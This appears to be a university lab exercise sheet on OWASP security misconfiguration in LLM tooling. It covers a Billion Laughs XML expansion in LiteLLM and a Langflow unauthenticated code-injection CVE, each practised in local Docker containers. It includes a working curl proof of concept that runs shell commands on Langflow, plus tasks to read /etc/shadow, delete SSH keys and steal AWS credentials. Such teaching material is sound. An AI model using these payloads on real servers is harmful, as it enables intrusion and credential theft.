@@ -1,0 +1,81 @@
+Exercises: A02:2025 - Security Misconfiguration
+
+2.1 CWE-776 LiteLLM is an open-source locally run proxy server that provides an OpenAI-compatible API.
+It interfaces with a large number of providers that do the inference. To handle the inference, a popular
+open-source inference engine is Ollama.
+In version 1.35.17 LiteLLM is vulnerable to Improper Restriction of Recursive Entity References in
+DTDs (’XML Entity Expansion’), which means it uses XML documents and allows their structure to be
+defined with a Document Type Definition (DTD), but it does not properly control the number of recursive
+definitions of entities. Vulnerability can be found in parse_xml_params function.
+(a) Using the prepared Docker image, run vulnerable LiteLLM:
+docker run -it docker.io/mazurkatarzyna/cwe-776-ex1:latest # if using Docker
+podman run -it docker.io/mazurkatarzyna/cwe-776-ex1:latest # if using Podman
+
+Once launched, the vulnerable library will be available inside container.
+(b) Inside the Docker container, there are all the needed dependecies installed. Vulnerable code is also
+available on Github. (You can also find it in litellm-1.35.17.zip.) Vulnerable function is defined
+here.
+(c) Analyze the code of the vulnerable parse_xml_params function and attempt to use it to demonstrate
+its vulnerability. You only need to modify the payload to perform the well-known Billion Laughs
+attack. Run the following command inside the Docker container and use the nano editor to modify
+the payload:
+nano app.py
+
+(d) Run the code inside the container:
+python3 app.py
+
+What happened when you ran the code?
+(e) Using the prepared Docker image, run the fixed version of LiteLLM (without the vulnerability):
+docker run -it docker.io/mazurkatarzyna/cwe-776-ex1-fix:latest # if using Docker
+podman run -it docker.io/mazurkatarzyna/cwe-776-ex1-fix:latest # if using Podman
+
+Once launched, the fixed library will be available inside container.
+(f) Use the exploit you prepared in exercise 2.1d to see if it works this time. Did the attack succeed?
+(g) Estimate the criticality level of the vulnerability using CVSS calculator.
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+1
+
+2.2 CVE-2025-3248, CWE-306 Langflow is a powerful tool for building and deploying AI-powered agents
+and workflows.
+Langflow versions prior to version 1.3.0 are susceptible to code injection in the /api/v1/validate/code
+endpoint. A remote and unauthenticated attacker can send crafted HTTP requests to execute arbitrary
+code on Langflow server. Detailed analysis of this vulnerability can be found here.
+(a) Using the prepared Docker image, run vulnerable LiteLLM:
+docker run -p 7860:7860 --name langflow docker.io/mazurkatarzyna/cve-2025-3248 # if using Docker
+podman run -p 7860:7860 --name langflow docker.io/mazurkatarzyna/cve-2025-3248 # if using Podman
+
+Once launched, vulnerable Langflow will be available at http://127.0.0.1:7860.
+(b) Open http://127.0.0.1:7860/docs and explore the API documentation. Locate the /api/v1/
+validate/code endpoint and test it. Identify the required parameters, determine how to send a
+request using cURL, and examine the response returned by the API.
+(c) The code below can execute the id command on the remote server:
+curl -s -X POST http://localhost:7860/api/v1/validate/code \
+-H 'Content-Type: application/json' \
+-d @- <<'EOF'
+{"code":
+"@exec(\"raise Exception(__import__('subprocess').check_output('id',shell=True))\")\ndef foo():\n pass"}
+EOF
+
+The «’EOF’ (quoted EOF) means the shell does zero processing on the body - no variable expansion,
+no quote interpretation, nothing. What you type is exactly what gets sent.
+
+(d) Modify the code from exercise 2.2c so that it reads the contents of the /etc/passwd, /etc/shadow
+and /etc/hosts files.
+(e) Modify the code from exercise 2.2c so that it checks if there are any SSH keys on server (in
+/root/.ssh/ path), and if so, removes them.
+(f) Modify the code from exercise 2.2c so that it steals the AWS credentials and overwrites the existing
+AWS credentials file.
+To verify that the credentials have been modified, run the credentials check again or access the
+container using the following command:
+docker exec -it langflow bash # if using Docker
+podman exec -it langflow bash # if using Podman
+(g) Check how the authors fixed the vulnerability here.
+(h) Estimate the criticality level of the vulnerability using CVSS calculator.
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+2
+
+
